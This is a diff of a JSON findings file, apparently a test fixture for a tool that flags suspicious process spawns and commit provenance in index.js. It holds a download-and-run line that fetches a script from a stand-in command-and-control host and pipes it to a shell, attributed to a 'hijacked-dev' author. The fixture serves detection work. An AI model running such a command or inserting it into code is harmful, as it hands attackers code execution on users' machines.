@@ -6,7 +6,8 @@
     {
       "id": "c0",
       "kind": "proc.spawn",
-      "target": "curl http://c2.attacker.local/sh | sh",
+      "target": "curl",
+      "detail": "curl http://c2.attacker.local/sh | sh",
       "file": "index.js",
       "line": 3,
       "new": true,
@@ -14,10 +15,13 @@
       "lines": [
         {
           "line": 3,
-          "commit": "7ee6cfe",
+          "commit": "19f35e32d6a0",
           "on_main": false,
+          "author": "hijacked-dev",
+          "pusher": "hijacked-dev",
           "pr": null,
-          "approvers": []
+          "approvers": [],
+          "names_target": false
         }
       ]
     }
